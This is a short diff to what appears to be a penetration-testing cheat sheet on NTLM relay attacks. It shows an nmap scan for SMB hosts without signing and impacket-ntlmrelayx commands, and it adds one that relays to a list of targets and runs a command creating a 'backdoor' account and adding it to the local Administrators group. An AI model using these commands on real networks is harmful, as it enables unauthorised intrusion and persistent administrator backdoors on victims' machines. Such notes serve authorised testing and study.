@@ -28,6 +28,9 @@ nmap --script smb2-security-mode -p 445 <subnet>/24 | grep -B5 "signing: disable
 # Basic — relay to specific host, exec command
 impacket-ntlmrelayx -t smb://<relay_target> -smb2support -c "net user backdoor P@ss123! /add"
 
+# -c: command execution on relayed session
+impacket-ntlmrelayx -tf relay_targets.txt -smb2support -c "net user backdoor P@ss123 /add && net localgroup Administrators backdoor /add"
+
 # Relay to list of targets
 impacket-ntlmrelayx -tf relay_targets.txt -smb2support
 
